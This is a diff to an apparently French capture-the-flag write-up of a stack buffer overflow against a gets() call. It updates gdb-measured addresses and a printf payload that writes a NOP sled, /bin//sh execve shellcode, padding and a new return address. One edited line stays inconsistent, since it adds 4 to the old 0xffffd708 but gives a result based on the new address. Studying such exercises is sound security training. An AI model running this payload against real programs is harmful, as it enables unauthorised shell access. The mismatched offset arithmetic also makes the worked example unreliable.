@@ -27,11 +27,11 @@
    (gdb) set follow-fork-mode child
    (gdb) b *0x804875e        # avant call gets
    (gdb) run
-   (gdb) p $ebp              # 0xffffd708
-   (gdb) p/x $esp+0x20       # buffer = 0xffffd670
+   (gdb) p $ebp              # 0xffffd588
+   (gdb) p/x $esp+0x20       # buffer = 0xffffd4f0
 
    # offset = (ebp + 4) - buffer
-            = (0xffffd708 + 4 = 0xffffd70c) - 0xffffd670
+            = (0xffffd708 + 4 = 0xffffd58c) - 0xffffd4f0
             = 0x9c = 156
 
    # 156 octets avant d'écraser l'adresse de ret.
@@ -112,7 +112,7 @@
    { printf '\x90%.0s' $(seq 1 80); \
      printf '\x31\xc0\xb0\x02\xcd\x80\x85\xc0\x74\x02\xeb\xfe\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x50\x53\x89\xe1\x31\xd2\xb0\x0b\xcd\x80'; \
      printf 'A%.0s' $(seq 1 39); \
-     printf '\xa0\xd6\xff\xff'; } > /tmp/final
+     printf '\x20\xd5\xff\xff'; } > /tmp/final
    ```
 
    **Exploitation :**
